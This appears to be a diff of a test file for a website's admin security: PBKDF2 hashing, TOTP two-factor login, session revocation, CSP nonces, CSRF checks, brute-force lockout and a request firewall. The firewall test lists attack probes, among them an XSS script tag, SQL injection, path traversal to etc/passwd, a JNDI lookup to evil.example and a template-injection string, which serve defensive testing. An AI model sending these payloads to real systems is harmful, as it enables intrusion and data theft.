@@ -11,17 +11,58 @@ async function loadWorker() {
   return worker;
 }
 
-const TEST_PASS = "Strong-Test-Pass-2026!";
-const TEST_PASS_HASH = `sha256:${crypto.createHash("sha256").update(TEST_PASS).digest("hex")}`;
+function makePbkdf2Hash(secret, iterations = 100_000) {
+  const salt = crypto.randomBytes(16);
+  const derived = crypto.pbkdf2Sync(secret, salt, iterations, 32, "sha256");
+  return `pbkdf2_sha256$${iterations}$${salt.toString("hex")}$${derived.toString("hex")}`;
+}
 
-function createTestEnv() {
+function base32ToBuffer(base32) {
+  const alphabet = "ABCDEFGHIJKLMNOPQRSTUVWXYZ234567";
+  const cleaned = base32.toUpperCase().replace(/[^A-Z2-7]/g, "");
+  let bits = 0;
+  let value = 0;
+  const out = [];
+  for (const ch of cleaned) {
+    value = (value << 5) | alphabet.indexOf(ch);
+    bits += 5;
+    if (bits >= 8) {
+      out.push((value >>> (bits - 8)) & 255);
+      bits -= 8;
+    }
+  }
+  return Buffer.from(out);
+}
+
+function computeTotp(base32Secret, stepOffset = 0) {
+  const key = base32ToBuffer(base32Secret);
+  const counter = Math.floor(Date.now() / 1000 / 30) + stepOffset;
+  const msg = Buffer.alloc(8);
+  msg.writeUInt32BE(counter, 4);
+  const mac = crypto.createHmac("sha1", key).update(msg).digest();
+  const offset = mac[mac.length - 1] & 0x0f;
+  const bin =
+    ((mac[offset] & 0x7f) << 24) |
+    ((mac[offset + 1] & 0xff) << 16) |
+    ((mac[offset + 2] & 0xff) << 8) |
+    (mac[offset + 3] & 0xff);
+  return String(bin % 1_000_000).padStart(6, "0");
+}
+
+const TEST_PASS = "Strong-Test-Pass-2026!";
+const TEST_PASS_PBKDF2 = makePbkdf2Hash(TEST_PASS, 100_000);
+const TEST_TOTP_SECRET = "JBSWY3DPEHPK3PXPJBSWY3DPEHPK3PXP";
+
+function createTestEnv(overrides = {}) {
   return {
     ASSETS: { fetch: async () => new Response("Not found", { status: 404 }) },
     INTERNAL_SYNC_TOKEN: "sync-secret-token-for-unit-test",
     ADMIN_USERNAME: "owner",
-    ADMIN_PASSWORD_HASH: TEST_PASS_HASH,
+    ADMIN_PASSWORD_HASH: TEST_PASS_PBKDF2,
     ADMIN_SESSION_SECRET: "session-secret-key-at-least-32-chars-long",
     ANALYTICS_DAILY_SALT_SECRET: "daily-salt-secret-for-unit-test",
+    SECURITY_BLOCK_SECRET: "dedicated-security-block-secret-32-chars",
+    ...overrides,
   };
 }
 
@@ -29,7 +70,7 @@ const dummyCtx = { waitUntil() {}, passThroughOnException() {} };
 
 function localDb(context) {
   const db = new DatabaseSync(":memory:");
-  for (const migration of ["0000_big_tempest.sql", "0001_reviewed_services.sql"]) {
+  for (const migration of ["0000_big_tempest.sql", "0001_reviewed_services.sql", "0004_auth_hardening.sql"]) {
     db.exec(readFileSync(new URL("../drizzle/" + migration, import.meta.url), "utf8"));
   }
   context.after(() => db.close());
@@ -78,80 +119,185 @@ function send(worker, env, path, body, headers = {}) {
   );
 }
 
-async function login(worker, env) {
-  const response = await send(worker, env, "/api/admin/login", { username: env.ADMIN_USERNAME, password: TEST_PASS });
+async function login(worker, env, totp = "") {
+  const response = await send(worker, env, "/api/admin/login", { username: env.ADMIN_USERNAME, password: TEST_PASS, totp });
   assert.equal(response.status, 200);
   return { Cookie: response.headers.get("set-cookie").split(";")[0] };
 }
 
-test("未登录访客无法读取任何管理员统计、安全或审计接口（严格返回 401）", async () => {
+test("未登录访客无法读取任何管理员接口，且登录页使用随机 CSP Nonce（零 unsafe-inline）", async () => {
   const worker = await loadWorker();
-  const env = createTestEnv();
+  const env = createTestEnv({ ADMIN_TOTP_SECRET: TEST_TOTP_SECRET, ADMIN_REQUIRE_TOTP: "true" });
 
   for (const path of ["/api/admin/stats", "/api/admin/security", "/api/admin/audit"]) {
     const res = await worker.fetch(new Request(`https://example.com${path}`), env, dummyCtx);
     assert.equal(res.status, 401, `${path} 未登录必须返回 401`);
     assert.match(res.headers.get("cache-control") || "", /no-store/i);
     assert.match(res.headers.get("x-robots-tag") || "", /noindex/i);
+    assert.equal(res.headers.get("referrer-policy"), "no-referrer");
+    assert.equal(res.headers.get("cross-origin-opener-policy"), "same-origin");
+    assert.equal(res.headers.get("cross-origin-resource-policy"), "same-origin");
+    assert.equal(res.headers.get("x-permitted-cross-domain-policies"), "none");
   }
 
-  const loginPage = await worker.fetch(new Request("https://example.com/admin"), env, dummyCtx);
-  assert.equal(loginPage.status, 200);
-  const html = await loginPage.text();
+  const loginPage1 = await worker.fetch(new Request("https://example.com/admin"), env, dummyCtx);
+  const loginPage2 = await worker.fetch(new Request("https://example.com/admin"), env, dummyCtx);
+  assert.equal(loginPage1.status, 200);
+  const csp1 = loginPage1.headers.get("content-security-policy") || "";
+  const csp2 = loginPage2.headers.get("content-security-policy") || "";
+  assert.doesNotMatch(csp1, /unsafe-inline|unsafe-eval/i, "后台 CSP 严禁 unsafe-inline/unsafe-eval");
+  const nonce1 = csp1.match(/script-src 'nonce-([^']+)'/)?.[1];
+  const nonce2 = csp2.match(/script-src 'nonce-([^']+)'/)?.[1];
+  assert.ok(nonce1 && nonce1.length >= 16, "后台 CSP 必须签发高熵随机 nonce");
+  assert.notEqual(nonce1, nonce2, "每次请求必须生成全新 CSP nonce");
+
+  const html = await loginPage1.text();
   assert.match(html, /管理员身份验证/);
+  assert.match(html, new RegExp(`<script nonce="${nonce1.replace(/[.*+?^${}()|[\]\\]/g, "\\$&")}">`));
+  assert.doesNotMatch(html, /\sstyle="/i, "后台 HTML 不得含内联 style 属性");
   assert.doesNotMatch(html, /uniqueVisitorsEstimate|去重访客估算|一键解封|sync-secret-token/);
-  assert.match(loginPage.headers.get("x-robots-tag") || "", /noindex/i);
+  assert.match(loginPage1.headers.get("x-robots-tag") || "", /noindex/i);
 });
 
-test("管理员凭正确密码登录后签发 HttpOnly Secure SameSite=Strict 会话并可访问后台", async () => {
+test("PBKDF2-SHA256 + 强制 2FA TOTP 登录、防重放、恢复码、__Host- Cookie 与服务端会话吊销", async (context) => {
   const worker = await loadWorker();
-  const env = createTestEnv();
+  const db = localDb(context);
+  const recoveryCode = "AB12-CD34-EF56";
+  await db
+    .prepare("INSERT INTO admin_recovery_codes (code_hash, created_at) VALUES (?1, ?2)")
+    .bind(makePbkdf2Hash("AB12CD34EF56", 100_000), new Date().toISOString())
+    .run();
 
-  const badLogin = await send(worker, env, "/api/admin/login", { username: "owner", password: "wrong-password" });
-  assert.equal(badLogin.status, 401);
+  const env = createTestEnv({
+    DB: db,
+    ADMIN_TOTP_SECRET: TEST_TOTP_SECRET,
+    ADMIN_REQUIRE_TOTP: "true",
+  });
 
-  const okLogin = await send(worker, env, "/api/admin/login", { username: "owner", password: TEST_PASS });
+  // Missing or wrong TOTP rejected
+  assert.equal((await send(worker, env, "/api/admin/login", { username: "owner", password: TEST_PASS, totp: "000000" })).status, 401);
+
+  // Valid password + TOTP succeeds and sets __Host-dtg_admin_session
+  const liveCode = computeTotp(TEST_TOTP_SECRET, 0);
+  const okLogin = await send(worker, env, "/api/admin/login", { username: "owner", password: TEST_PASS, totp: liveCode });
   assert.equal(okLogin.status, 200);
   const setCookie = okLogin.headers.get("set-cookie") || "";
-  assert.match(setCookie, /dtg_admin_session=/);
+  assert.match(setCookie, /^__Host-dtg_admin_session=/);
   assert.match(setCookie, /HttpOnly/i);
   assert.match(setCookie, /Secure/i);
   assert.match(setCookie, /SameSite=Strict/i);
-
   const cookiePair = setCookie.split(";")[0];
 
-  const statsRes = await worker.fetch(
-    new Request("https://example.com/api/admin/stats?days=7", { headers: { Cookie: cookiePair } }),
+  // Unprefixed legacy cookie name MUST be rejected over HTTPS
+  const spoofedCookie = cookiePair.replace("__Host-dtg_admin_session=", "dtg_admin_session=");
+  const spoofRes = await worker.fetch(
+    new Request("https://example.com/api/admin/stats?days=7", { headers: { Cookie: spoofedCookie } }),
     env,
     dummyCtx,
   );
-  assert.equal(statsRes.status, 200);
-  const statsJson = await statsRes.json();
-  assert.ok("overview" in statsJson);
-  assert.ok("medianActiveSeconds" in statsJson.overview);
+  assert.equal(spoofRes.status, 401, "HTTPS 下必须拒绝非 __Host- 前缀 Cookie");
 
+  // Replaying the exact same TOTP code in the same 30s window MUST fail (anti-replay)
+  const replayLogin = await send(worker, env, "/api/admin/login", { username: "owner", password: TEST_PASS, totp: liveCode });
+  assert.equal(replayLogin.status, 401, "同一 30 秒窗口的 TOTP 码不可重放");
+
+  // Authenticated dashboard works & uses strict CSP nonce without inline styles
   const dashRes = await worker.fetch(
     new Request("https://example.com/admin", { headers: { Cookie: cookiePair } }),
     env,
     dummyCtx,
   );
   assert.equal(dashRes.status, 200);
+  assert.doesNotMatch(dashRes.headers.get("content-security-policy") || "", /unsafe-inline/i);
   const dashHtml = await dashRes.text();
   assert.match(dashHtml, /管理员私有控制台/);
-  assert.match(dashHtml, /有效停留中位数/);
+  assert.match(dashHtml, /吊销全部会话/);
+  assert.doesNotMatch(dashHtml, /\sstyle="/i);
+
+  // Server-side logout revokes that session immediately even if cookie is replayed
+  const logoutRes = await send(worker, env, "/api/admin/logout", {}, { Cookie: cookiePair });
+  assert.equal(logoutRes.status, 200);
+  const afterLogout = await worker.fetch(
+    new Request("https://example.com/api/admin/stats?days=7", { headers: { Cookie: cookiePair } }),
+    env,
+    dummyCtx,
+  );
+  assert.equal(afterLogout.status, 401, "退出登录后旧 Cookie 必须在服务端立即失效");
+
+  // One-time recovery code succeeds once and fails on second use
+  const recLogin1 = await send(worker, env, "/api/admin/login", { username: "owner", password: TEST_PASS, totp: recoveryCode });
+  assert.equal(recLogin1.status, 200, "有效一次性恢复码应允许登录");
+  const recCookie = recLogin1.headers.get("set-cookie").split(";")[0];
+  const recLogin2 = await send(worker, env, "/api/admin/login", { username: "owner", password: TEST_PASS, totp: recoveryCode });
+  assert.equal(recLogin2.status, 401, "一次性恢复码使用后必须作废");
+
+  // Revoke-all invalidates all existing sessions server-side
+  const revokeAll = await send(worker, env, "/api/admin/logout-all", {}, { Cookie: recCookie });
+  assert.equal(revokeAll.status, 200);
+  const afterRevokeAll = await worker.fetch(
+    new Request("https://example.com/api/admin/audit", { headers: { Cookie: recCookie } }),
+    env,
+    dummyCtx,
+  );
+  assert.equal(afterRevokeAll.status, 401, "吊销全部会话后旧会话必须全部失效");
 });
 
-test("高置信度扫描与攻击载荷单次 403 拦截，正常浏览与输错网址绝不误封", async () => {
+test("D1 全局防爆破锁定（跨实例生效）+ CSRF 与 Content-Type 严格校验", async (context) => {
+  const worker1 = await loadWorker();
+  const worker2 = await loadWorker();
+  const db = localDb(context);
+  const env = createTestEnv({ DB: db });
+  const attackerIp = { "CF-Connecting-IP": "198.51.100.44" };
+
+  // Missing Origin/Referer rejected with 403
+  const noOrigin = await worker1.fetch(
+    new Request("https://example.com/api/admin/login", {
+      method: "POST",
+      headers: { "Content-Type": "application/json", "User-Agent": normalAgent },
+      body: JSON.stringify({ username: "owner", password: "bad" }),
+    }),
+    env,
+    dummyCtx,
+  );
+  assert.equal(noOrigin.status, 403);
+
+  // Wrong Content-Type rejected with 415
+  const badCt = await worker1.fetch(
+    new Request("https://example.com/api/admin/login", {
+      method: "POST",
+      headers: { "Content-Type": "text/plain", Origin: origin, "User-Agent": normalAgent },
+      body: "username=owner",
+    }),
+    env,
+    dummyCtx,
+  );
+  assert.equal(badCt.status, 415);
+
+  // 5 failed attempts trigger D1 global lockout enforced even by a fresh Worker isolate
+  for (let i = 0; i < 5; i += 1) {
+    const res = await send(worker1, env, "/api/admin/login", { username: "owner", password: `wrong-${i}` }, attackerIp);
+    assert.equal(res.status, 401);
+  }
+  const lockedOnFreshIsolate = await send(worker2, env, "/api/admin/login", { username: "owner", password: TEST_PASS }, attackerIp);
+  assert.equal(lockedOnFreshIsolate.status, 429, "跨实例也必须命中 D1 全局防爆破锁定");
+  assert.ok(Number(lockedOnFreshIsolate.headers.get("retry-after")) > 0);
+});
+
+test("高置信度扫描与攻击载荷单次 403 拦截，异常方法与超长 URI 拒绝，正常浏览绝不误封", async () => {
   const worker = await loadWorker();
   const env = createTestEnv();
 
   const maliciousUrls = [
     "https://example.com/.env",
+    "https://example.com/.env.local",
     "https://example.com/wp-login.php",
+    "https://example.com/wp-includes/wlwmanifest.xml",
     "https://example.com/.git/config",
     "https://example.com/search?q=<script>alert(1)</script>",
     "https://example.com/nodes?id=1%20UNION%20SELECT%201,2,3",
     "https://example.com/..%2f..%2fetc/passwd",
+    "https://example.com/nodes?q=${jndi:ldap://evil.example/a}",
+    "https://example.com/search?q={{''.__class__.__mro__}}",
   ];
   for (const url of maliciousUrls) {
     const res = await worker.fetch(new Request(url), env, dummyCtx);
@@ -160,6 +306,10 @@ test("高置信度扫描与攻击载荷单次 403 拦截，正常浏览与输错
     const body = await res.text();
     assert.match(body, /反馈申诉/);
   }
+
+  // Disallowed HTTP method & oversized URI
+  assert.equal((await worker.fetch(new Request("https://example.com/nodes", { method: "DELETE" }), env, dummyCtx)).status, 405);
+  assert.equal((await worker.fetch(new Request(`https://example.com/search?q=${"a".repeat(2100)}`), env, dummyCtx)).status, 414);
 
   const internalRes = await worker.fetch(
     new Request("https://example.com/.env", { headers: { "X-DTG-Sync-Token": env.INTERNAL_SYNC_TOKEN } }),
